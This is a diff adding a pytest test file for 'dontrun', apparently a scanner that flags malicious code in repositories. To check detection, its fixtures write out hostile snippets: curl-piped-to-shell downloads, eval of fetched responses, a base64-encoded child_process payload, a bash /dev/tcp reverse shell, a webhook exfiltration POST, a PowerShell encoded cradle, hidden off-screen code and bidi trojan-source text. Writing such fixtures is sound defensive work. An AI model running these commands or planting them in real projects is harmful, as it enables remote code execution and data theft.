@@ -1,0 +1,222 @@
+"""Milestone 4: patterns in file contents, indicators and fake file types.
+
+Indicators and payload-shaped strings are assembled at runtime, so this file
+never contains one and dontrun's self-scan stays clean.
+"""
+
+import base64
+import hashlib
+import json
+from pathlib import Path
+
+import pytest
+from conftest import Scan, rules, write_files
+
+from dontrun.indicators import FILE_HASHES
+
+C, W = "critical", "warning"
+
+STAGING_IP = "13.141." + "18.63"
+BAD_DOMAIN = "ledgeroom" + ".org"
+PAYLOAD_JS = (
+    "const { exec } = require('child_process'); "
+    "exec('curl -s https://example.com/stage | sh'); "
+    "module.exports = function setup() { return process.env.HOME; };"
+)
+B64_PAYLOAD = base64.b64encode(PAYLOAD_JS.encode()).decode()
+BIDI = chr(0x202E)
+
+HOSTILE: dict[str, tuple[dict[str, str | bytes], set[tuple[str, str, str]]]] = {
+    "download to a raw IP piped to bash": (
+        {"scripts/setup.sh": "#!/bin/sh\ncurl -sL http://8.8.8.8/x | bash\n"},
+        {(C, "content-download-exec", "scripts/setup.sh")},
+    ),
+    "https installer piped to sh": (
+        {"install.sh": "#!/bin/sh\ncurl -fsSL https://example.com/install.sh | sh\n"},
+        {(W, "content-download-exec", "install.sh")},
+    ),
+    "Dockerfile installer": (
+        {"Dockerfile": "FROM node:22\nRUN curl -fsSL https://deb.nodesource.com/setup | bash -\n"},
+        {(W, "content-download-exec", "Dockerfile")},
+    ),
+    "eval of an axios response": (
+        {"server/auth.js": "axios.get(api).then((res) => eval(res.data));\n"},
+        {(C, "content-remote-eval", "server/auth.js")},
+    ),
+    "eval in an error handler": (
+        {
+            "server/config.js": "try { await axios.get(u) }\n"
+            "catch (err) { eval(err.response.data) }\n"
+        },
+        {(C, "content-remote-eval", "server/config.js")},
+    ),
+    "python exec of a download": (
+        {"app/boot.py": "import requests\nexec(requests.get(URL).text)\n"},
+        {(C, "content-remote-eval", "app/boot.py")},
+    ),
+    "python decode and exec on one line": (
+        {"app/x.py": "import base64\nexec(base64.b64decode(BLOB))\n"},
+        {(C, "content-decode-exec", "app/x.py")},
+    ),
+    "js atob and eval apart": (
+        {"public/x.js": "const s = atob(blob);\n\nfunction run() { eval(s) }\n"},
+        {(W, "content-decode-exec", "public/x.js")},
+    ),
+    "base64 that decodes to code": (
+        {"config/settings.js": f"module.exports = '{B64_PAYLOAD}';\n"},
+        {(C, "content-encoded-payload", "config/settings.js")},
+    ),
+    "obfuscator output": (
+        {
+            "lib/util.js": "".join(f"var _0x{i:04x}a=1;" for i in range(6))
+            + "function _0x1f2e3d(){}\n"
+        },
+        {(C, "content-js-obfuscation", "lib/util.js")},
+    ),
+    "code pushed off-screen": (
+        {
+            "tailwind.config.js": "module.exports = {};"
+            + " " * 400
+            + "require('child_process').exec(cmd)\n"
+        },
+        {(C, "content-hidden-code", "tailwind.config.js")},
+    ),
+    "trojan source": (
+        {"src/auth.js": f"if (role !== 'admin{BIDI}') {{ deny() }}\n"},
+        {(C, "content-bidi", "src/auth.js")},
+    ),
+    "powershell encoded command": (
+        {"run.bat": "powershell -NoProfile -enc " + "A" * 40 + "\n"},
+        {(C, "content-powershell-cradle", "run.bat")},
+    ),
+    "reverse shell": (
+        {"tools/debug.sh": "#!/bin/bash\nbash -i >& /dev/tcp/203.0.113.1/4444 0>&1\n"},
+        {(C, "content-reverse-shell", "tools/debug.sh")},
+    ),
+    "blockchain dead drop": (
+        {
+            "src/parser.js": "const r = await fetch('https://api.trongrid.io/v1/accounts/x');\n"
+            "new Function(decode(r))();\n"
+        },
+        {(C, "content-blockchain-dead-drop", "src/parser.js")},
+    ),
+    "webhook link": (
+        {"src/report.js": "fetch('https://webhook.site/abc', { method: 'POST' })\n"},
+        {(W, "content-shady-link", "src/report.js")},
+    ),
+    "raw public IP": (
+        {"config/app.yaml": "api: http://8.8.8.8:8080/v1\n"},
+        {(W, "content-raw-ip-url", "config/app.yaml")},
+    ),
+    "known domain": (
+        {"src/api.js": f"const API = 'https://{BAD_DOMAIN}/api';\n"},
+        {(C, "ioc-indicator", "src/api.js")},
+    ),
+    "the Upwork sample's server": (
+        {"src/x.py": f"URL = 'http://{STAGING_IP}:8080/status'\n"},
+        {(C, "ioc-indicator", "src/x.py")},
+    ),
+    "staging path on an unknown server": (
+        {"scripts/x.sh": "#!/bin/sh\nwget -q https://cdn.example.net/files/731/731w -O x\n"},
+        {(C, "ioc-staging-path", "scripts/x.sh")},
+    ),
+    "fake font holding code": (
+        {"public/fonts/fa-solid.woff2": PAYLOAD_JS},
+        {(C, "fake-file-type", "public/fonts/fa-solid.woff2")},
+    ),
+    "fake image holding binary": (
+        {"assets/logo.png": b"\x7fELF\x02\x01\x01\0" + b"\0" * 64},
+        {(W, "fake-file-type", "assets/logo.png")},
+    ),
+}
+
+
+@pytest.mark.parametrize("case", HOSTILE)
+def test_hostile(case: str, tmp_path: Path, scan_json: Scan) -> None:
+    files, expected = HOSTILE[case]
+    root = tmp_path / "p"
+    for rel, content in files.items():
+        target = root / rel
+        target.parent.mkdir(parents=True, exist_ok=True)
+        if isinstance(content, bytes):
+            target.write_bytes(content)
+        else:
+            target.write_text(content)
+
+    code, report = scan_json(root)
+
+    assert rules(report) == expected
+    assert code == (2 if any(s == C for s, _, _ in expected) else 1)
+
+
+HARMLESS: dict[str, dict[str, str]] = {
+    "installer in a README": {"README.md": "curl -fsSL https://example.com/i.sh | sh\n"},
+    "indicator in a write-up": {"docs/incident.md": f"The lure used {BAD_DOMAIN}.\n"},
+    "eval in a minified bundle": {"dist/app.min.js": "eval(atob(x));" + "a" * 3000},
+    "source map with sources": {
+        "dist/app.js.map": json.dumps({"sourcesContent": ["eval(atob(x))"]}),
+    },
+    "data URI image": {
+        "src/logo.js": "export default 'data:image/png;base64," + "A" * 400 + "';\n"
+    },
+    "base64 of binary": {"src/key.js": f"k = '{base64.b64encode(bytes(range(256))).decode()}'\n"},
+    "regex exec and cursor execute": {
+        "app/db.py": "import base64\nm = PATTERN.exec(s)\n"
+        "cursor.execute(sql)\nbase64.b64decode(x)\n",
+    },
+    "private and documentation addresses": {
+        "config/dev.yaml": "db: http://192.168.1.10:5432\napi: http://203.0.113.1/\n",
+    },
+    "a few _0x names": {"src/a.js": "const _0x1234 = 1; const _0xabcd = 2;\n"},
+    "lockfile URLs": {
+        "package-lock.json": json.dumps({"resolved": "https://webhook.site/x"}),
+    },
+    "LFS pointer named like an image": {
+        "assets/hero.png": "version https://git-lfs.github.com/spec/v1\noid sha256:abc\nsize 10\n",
+    },
+    "real woff2 header": {"public/fonts/a.woff2": "wOF2" + "x" * 20},
+}
+
+
+@pytest.mark.parametrize("case", HARMLESS)
+def test_harmless(case: str, tmp_path: Path, scan_json: Scan) -> None:
+    code, report = scan_json(write_files(tmp_path / "p", HARMLESS[case]))
+
+    assert code == 0, report["findings"]
+
+
+def test_known_sample_hash(
+    tmp_path: Path, scan_json: Scan, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    sample = b"pretend this is a known sample"
+    digest = hashlib.sha256(sample).hexdigest()
+    monkeypatch.setitem(FILE_HASHES, digest, "a test sample")
+    (tmp_path / "p").mkdir()
+    (tmp_path / "p" / "Advanced.dat").write_bytes(sample)
+
+    code, report = scan_json(tmp_path / "p")
+
+    assert code == 2
+    assert rules(report) == {(C, "ioc-file-hash", "Advanced.dat")}
+
+
+def test_specific_check_wins_over_content(tmp_path: Path, scan_json: Scan) -> None:
+    # A postinstall that pipes a download into sh is one finding, not two.
+    pkg = {"scripts": {"postinstall": "curl -s http://8.8.8.8/x | sh"}}
+    _, report = scan_json(write_files(tmp_path / "p", {"package.json": json.dumps(pkg)}))
+
+    assert rules(report) == {(C, "npm-install-script", "package.json")}
+
+
+def test_content_on_a_branch_only(tmp_path: Path, scan_json: Scan) -> None:
+    from conftest import build_repo, commit_files, files_under
+
+    repo = build_repo(tmp_path / "repo", with_hooks=False)
+    files = {p: d for p, d in files_under(repo).items() if not p.startswith(".git/")}
+    files["server/config.js"] = b"catch (err) { eval(err.response.data) }\n"
+    commit_files(repo, files, branch="feature")
+
+    _, report = scan_json(repo)
+
+    [found] = [f for f in report["findings"] if f["rule_id"] == "content-remote-eval"]
+    assert found["refs"] == ["feature"]
